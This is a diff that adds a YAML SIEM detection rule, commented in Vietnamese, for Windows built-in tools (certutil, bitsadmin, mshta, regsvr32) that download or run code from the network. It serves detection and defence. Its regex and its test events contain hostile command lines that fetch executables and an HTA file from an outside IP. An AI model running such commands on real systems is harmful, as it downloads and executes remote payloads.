@@ -1,0 +1,25 @@
+# Công cụ có sẵn của Windows bị dùng để tải hay chạy mã từ mạng: certutil, bitsadmin, mshta, regsvr32. PowerShell đã
+# có luật windows-powershell-ma-hoa. Chưa thử trên Windows thật (TD-79).
+id: windows-cong-cu-tai-tep
+version: 1
+name: Công cụ Windows tải hay chạy mã từ mạng
+author: siem-go
+license: MIT
+severity: high
+mode: record
+kind: realtime
+entity: [device.hostname, user.name]
+requires: [process.cmd_line]
+cooldown: 30m
+technique: [T1105, T1218]
+ignore_when: 'Bộ cài nội bộ dùng certutil hay bitsadmin để tải gói từ máy chủ của tổ chức.'
+suspicious_when: 'Địa chỉ tải ở ngoài tổ chức, tệp lưu vào thư mục tạm, hay tiến trình cha là chương trình văn phòng.'
+query: |
+  class_uid=1007
+  process.cmd_line =~ "certutil(\.exe)?\s.*(-urlcache\s.*https?://|-decode\s)|bitsadmin(\.exe)?\s.*/transfer\s|mshta(\.exe)?\s.*(https?://|javascript:|vbscript:)|regsvr32(\.exe)?\s.*/i:https?://"
+tests:
+  - match: {parser: sysmon, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Sysmon"/><EventID>1</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="Image">C:\Windows\System32\certutil.exe</Data><Data Name="CommandLine">certutil.exe -urlcache -split -f http://45.9.1.2/a.exe a.exe</Data><Data Name="ParentImage">C:\Windows\explorer.exe</Data><Data Name="User">CORP\an</Data><Data Name="ProcessId">4242</Data><Data Name="ParentProcessId">1200</Data></EventData></Event>'}
+  - match: {parser: windows-security, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Security</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="SubjectUserName">an</Data><Data Name="NewProcessName">C:\Windows\System32\mshta.exe</Data><Data Name="CommandLine">mshta.exe http://45.9.1.2/x.hta</Data><Data Name="ParentProcessName">C:\Windows\explorer.exe</Data><Data Name="NewProcessId">0x1092</Data><Data Name="ProcessId">0x4b0</Data></EventData></Event>'}
+  # Gần giống: certutil xem chứng chỉ.
+  - no_match: {parser: sysmon, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Sysmon"/><EventID>1</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="Image">C:\Windows\System32\certutil.exe</Data><Data Name="CommandLine">certutil.exe -dump server.cer</Data><Data Name="ParentImage">C:\Windows\explorer.exe</Data><Data Name="User">CORP\an</Data><Data Name="ProcessId">4242</Data><Data Name="ParentProcessId">1200</Data></EventData></Event>'}
+  - no_match: {parser: windows-security, raw: '<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><TimeCreated SystemTime="2026-12-30T03:00:00Z"/><Channel>Security</Channel><Computer>WIN-01</Computer></System><EventData><Data Name="SubjectUserName">an</Data><Data Name="NewProcessName">C:\Windows\System32\regsvr32.exe</Data><Data Name="CommandLine">regsvr32 /s C:\Program Files\Acme\acme.dll</Data><Data Name="ParentProcessName">C:\Windows\explorer.exe</Data><Data Name="NewProcessId">0x1092</Data><Data Name="ProcessId">0x4b0</Data></EventData></Event>'}
